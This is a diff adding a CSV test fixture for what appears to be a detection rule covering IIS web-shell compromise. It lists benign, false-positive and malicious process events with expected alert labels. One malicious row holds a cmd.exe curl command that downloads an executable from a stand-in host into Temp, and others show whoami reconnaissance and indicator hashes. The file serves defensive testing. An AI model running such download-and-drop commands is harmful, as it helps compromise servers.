@@ -1,0 +1,15 @@
+case,expect,ParentImage,Image,CommandLine,Hashes
+benign_sihost,none,C:\Windows\System32\svchost.exe,C:\Windows\System32\sihost.exe,sihost.exe,
+benign_w3wp_compile,none,C:\Windows\System32\inetsrv\w3wp.exe,C:\Windows\Microsoft.NET\Framework64\v4.0.30319\vbc.exe,vbc.exe /noconfig,
+benign_browser,none,C:\Windows\explorer.exe,C:\Program Files\Browser\browser.exe,browser.exe https://example.com/iis.example, 
+benign_iis_word_in_path,none,C:\Windows\explorer.exe,C:\inetpub\tools\iisreset_helper.exe,iisreset_helper.exe,
+autohunt_sihosts,autohunt_payload_process_or_file,C:\Windows\System32\inetsrv\w3wp.exe,C:\Windows\Temp\sihosts.exe,C:\Windows\Temp\sihosts.exe,
+autohunt_iis_exe,autohunt_payload_process_or_file,C:\Windows\Temp\sihosts.exe,C:\ProgramData\iis.exe,C:\ProgramData\iis.exe,
+autohunt_cmd_download,autohunt_payload_process_or_file,C:\Windows\System32\inetsrv\w3wp.exe,C:\Windows\System32\cmd.exe,cmd.exe /c curl http://i.jiancai008.test/sys/iis.exe -o C:\Windows\Temp\a.exe,
+kit_w3wp_cmd,kit_w3wp_suspicious_child,C:\Windows\System32\inetsrv\w3wp.exe,C:\Windows\System32\cmd.exe,cmd.exe /c whoami,
+autohunt_sha1_sihosts,autohunt_sha1_ioc,C:\Windows\System32\cmd.exe,C:\Windows\Temp\renamed.exe,renamed.exe,"MD5=00000000000000000000000000000000,SHA1=DC7354F29D4C16DD1311F0FE6CCA734D297C321B,SHA256=00"
+autohunt_sha1_iis,autohunt_sha1_ioc,C:\Windows\System32\cmd.exe,C:\Windows\Temp\x.exe,x.exe,SHA1=9F958B7BC46E3F8CBF64A56523D261524F4F1D6E
+fp_dir_iis_exe_log,none,C:\Windows\explorer.exe,C:\Windows\System32\cmd.exe,cmd.exe /c dir C:\inetpub\logs\iis.exe.log,
+fp_myiis_exe_cmdline,none,C:\Windows\explorer.exe,C:\Windows\System32\cmd.exe,cmd.exe /c C:\tools\myiis.exe /status,
+fp_iis_exe_bak_cmdline,none,C:\Windows\explorer.exe,C:\Windows\System32\cmd.exe,cmd.exe /c copy C:\tools\iis.exe.bak C:\temp,
+autohunt_quoted_iis_exe,autohunt_payload_process_or_file,C:\Windows\System32\inetsrv\w3wp.exe,C:\Windows\System32\cmd.exe,"cmd.exe /c ""C:\ProgramData\iis.exe""",
